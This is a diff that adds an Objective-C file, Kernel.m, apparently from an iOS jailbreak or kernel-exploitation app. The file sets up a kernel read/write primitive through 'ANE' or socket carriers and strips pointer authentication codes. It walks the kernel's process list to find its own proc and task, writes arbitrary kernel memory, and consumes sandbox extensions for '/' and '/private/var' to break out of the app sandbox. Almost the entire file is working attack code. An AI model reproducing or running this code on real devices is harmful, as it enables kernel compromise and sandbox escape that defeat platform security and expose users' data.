@@ -1,0 +1,92 @@
+// Kernel.m - see Kernel.h.
+#import "Kernel.h"
+#import "krw_ext.h"
+#import "sandbox_token.h"
+#import <UIKit/UIKit.h>
+#include <unistd.h>
+
+extern void app_log(const char *line);
+extern int64_t sandbox_extension_consume(const char *token);
+static void L(NSString *f, ...) { va_list ap; va_start(ap, f); NSString *s = [[NSString alloc] initWithFormat:f arguments:ap]; va_end(ap); app_log(s.UTF8String); }
+
+static KRWProcessLayout gLayout; static KRWInfo gInfo; static uint64_t gProc, gTask; static int gBulk, gSocket; static double gT0;
+
+uint64_t fc_strip(uint64_t pointer) {
+    register uint64_t x0 __asm__("x0") = pointer; __asm__(".long 0xdac147e0" : "+r"(x0));      // xpacd x0
+    return x0;
+}
+int fc_kread(uint64_t address, void *out, uint32_t size) { return krw_kreadbuf(address, out, size) == KRWStatusOK ? 0 : -1; }
+static int kptr(uint64_t p) { uint64_t u = p | 0x0f00000000000000ull; return u >= 0xfffffe0000000000ull && u < 0xfffffffffffff000ull; }
+
+int fc_kwrite64(const char *what, uint64_t address, uint64_t value, int live) {
+    uint64_t old = 0, now = 0;
+    if ((address & 7) || fc_kread(address, &old, 8)) { L(@"[K] %s: cannot read 0x%llx", what, address); return -1; }
+    if (old == value) return 0;
+    for (int attempt = 0; attempt < 3; attempt++) {
+        // socket carrier: one direct eight-byte copy
+        int s = gSocket ? krw_kwritebuf(address, &value, 8) : !value ? krw_kzero64(address) : value > old ? krw_kmax64(address, value) : krw_kwrite64_exact(address, value);
+        if (s != KRWStatusOK) { L(@"[K] %s: store at 0x%llx failed: %@", what, address, krw_last_error()); return -1; }
+        if (live) return 0;
+        // a store can become visible a little after the call returns
+        for (int i = 0; i < 40; i++) { if (fc_kread(address, &now, 8)) return -1; if (now == value) return 0; usleep(5000); }
+        L(@"[K] %s: 0x%llx reads 0x%llx, wanted 0x%llx (was 0x%llx), attempt %d", what, address, now, value, old, attempt);
+        old = now;
+    }
+    return -1;
+}
+
+// This process' proc: allproc, newest first.
+static uint64_t find_proc(void) {
+    uint64_t p = 0; int32_t self = getpid();
+    if (fc_kread(gLayout.allproc + gInfo.kernelSlide, &p, 8)) return 0;
+    for (int i = 0; i < 4096 && (p = fc_strip(p)) && kptr(p); i++) {
+        uint64_t next = 0; int32_t pid = -1;
+        if (fc_kread(p, &next, 8) || fc_kread(p + gLayout.procPidOffset, &pid, 4)) return 0;
+        if (pid == self) return p;
+        p = next;
+    }
+    return 0;
+}
+uint64_t fc_proc(void) { return gProc; }
+uint64_t fc_task(void) { return gTask; }
+
+int kernel_run(void (*hook)(void)) {
+    krw_log_block_t logger = ^(NSString *line) { if ([NSProcessInfo.processInfo.arguments containsObject:@"klog"]) app_log([NSString stringWithFormat:@"[K] %6.2f %@", CFAbsoluteTimeGetCurrent() - gT0, line].UTF8String); };
+    double t0 = CFAbsoluteTimeGetCurrent(); int rc = -1; gT0 = t0;
+    // A session must be closed by the process that opened it: the fast read path stays redirected otherwise, and the
+    // next session hangs until a reboot. Ask for background time so that leaving the app does not suspend it half-way.
+    UIApplication *app = UIApplication.sharedApplication; __block UIBackgroundTaskIdentifier task = UIBackgroundTaskInvalid;
+    task = [app beginBackgroundTaskWithName:@"kernel session" expirationHandler:^{ app_log("[K] background time is over while the kernel session is open"); [app endBackgroundTask:task]; task = UIBackgroundTaskInvalid; }];
+    int s = krw_init(logger);
+    if (s != KRWStatusOK) { L(@"[K] RESULT: kernel read/write not available (%d): %@", s, krw_last_error()); return -1; }
+    gInfo = krw_info(); gSocket = krw_ext_socket_carrier();
+    L(@"[K] %.1f s: kernel read/write ready (slide 0x%llx, %s carrier)", CFAbsoluteTimeGetCurrent() - t0, gInfo.kernelSlide, gSocket ? "socket" : "ANE");
+    do {
+        if (!krw_process_layout(&gLayout)) { L(@"[K] RESULT: no process layout for this kernel (%@)", krw_ext_last_error()); break; }
+        NSString *why = nil; NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(@[@"/private/var", @"/"], logger, &why);
+        int used = 0; for (NSString *path in tokens) if (sandbox_extension_consume(tokens[path].UTF8String) >= 0) used++;
+        if (!used) { L(@"[K] RESULT: no sandbox extension for the data volume (%@)", why); break; }
+        L(@"[K] %.1f s: read-write sandbox extensions: %d", CFAbsoluteTimeGetCurrent() - t0, used);
+        // ANE carrier: a bulk session makes reads 16-byte copies. The socket carrier reads directly.
+        if (!gSocket) { if (krw_kread_bulk_session_begin() != KRWStatusOK) { L(@"[K] RESULT: fast kernel reads are not available on this device (%@)", krw_last_error()); break; } gBulk = 1; }
+        uint64_t ro = 0, back = 0, task = 0;
+        gProc = find_proc();
+        if (!gProc || fc_kread(gProc + gLayout.procROOffset, &ro, 8) || fc_kread(fc_strip(ro), &back, 8) || fc_kread(fc_strip(ro) + 8, &task, 8) ||
+            ((fc_strip(back) ^ gProc) & 0x00ffffffffffffffull) || !kptr(fc_strip(task))) { L(@"[K] RESULT: own proc / task not found (proc 0x%llx ro 0x%llx task 0x%llx)", gProc, ro, task); }
+        else { gTask = fc_strip(task); L(@"[K] %.1f s: proc 0x%llx task 0x%llx", CFAbsoluteTimeGetCurrent() - t0, gProc, gTask); hook(); rc = 0; }
+    } while (0);
+    if (gBulk) { krw_kread_bulk_session_end(); gBulk = 0; }
+    int closed = krw_deinit();
+    L(@"[K] %.1f s: kernel session closed (%d)", CFAbsoluteTimeGetCurrent() - t0, closed);
+    if (task != UIBackgroundTaskInvalid) [app endBackgroundTask:task];
+    return rc;
+}
+
+static void selftest_hook(void) {
+    static uint8_t a[0x400], b[0x400]; double t0 = CFAbsoluteTimeGetCurrent();
+    int bad = fc_kread(gTask & ~0xfull, a, sizeof a) || fc_kread(gTask & ~0xfull, b, sizeof b);
+    uint64_t back = 0; if (!bad) memcpy(&back, a + 0, 8);
+    L(@"[K] self test: 2 x 0x400 bytes of the own task in %.0f ms (%d qwords differ between the two reads)", (CFAbsoluteTimeGetCurrent() - t0) * 1e3, ({ int d = 0; for (int i = 0; i < 0x400; i += 8) d += memcmp(a + i, b + i, 8) != 0; d; }));
+    L(@"[K] RESULT: kernel self test %s (task - proc = 0x%llx)", bad ? "FAILED" : "passed", gTask - gProc);
+}
+int kernel_selftest(void) { return kernel_run(selftest_hook); }
